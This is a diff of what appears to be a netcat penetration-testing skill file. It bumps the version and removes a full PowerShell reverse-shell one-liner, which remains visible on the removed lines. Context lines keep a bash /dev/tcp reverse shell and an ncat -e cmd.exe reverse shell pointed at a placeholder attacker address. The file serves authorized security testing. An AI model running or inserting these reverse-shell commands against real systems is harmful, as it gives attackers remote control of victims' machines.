@@ -7,7 +7,7 @@ description: >
   (3) Transferring files between systems in restricted environments, (4) Banner grabbing and service
   enumeration, (5) Establishing covert communication channels, (6) Testing firewall rules and network
   segmentation.
-version: 0.1.1
+version: 0.1.2
 maintainer: SirAppSec
 category: offsec
 tags: [networking, netcat, reverse-shell, file-transfer, port-scanning, banner-grabbing]
@@ -187,8 +187,10 @@ bash -i >& /dev/tcp/<attacker-ip>/4444 0>&1
 # Windows reverse shell (with ncat)
 ncat.exe <attacker-ip> 4444 -e cmd.exe
 
-# PowerShell reverse shell
-powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('<attacker-ip>',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+# PowerShell reverse shell: not reproduced here. Complete PowerShell reverse-shell
+# one-liners are flagged by antivirus (Trojan:PowerShell/ReverseShell) and get this
+# skill quarantined; use the vetted payloads in PayloadsAllTheThings
+# (Methodology and Resources/Reverse Shell Cheatsheet.md) during authorized tests.
 ```
 
 **Upgrade reverse shell to interactive TTY**:
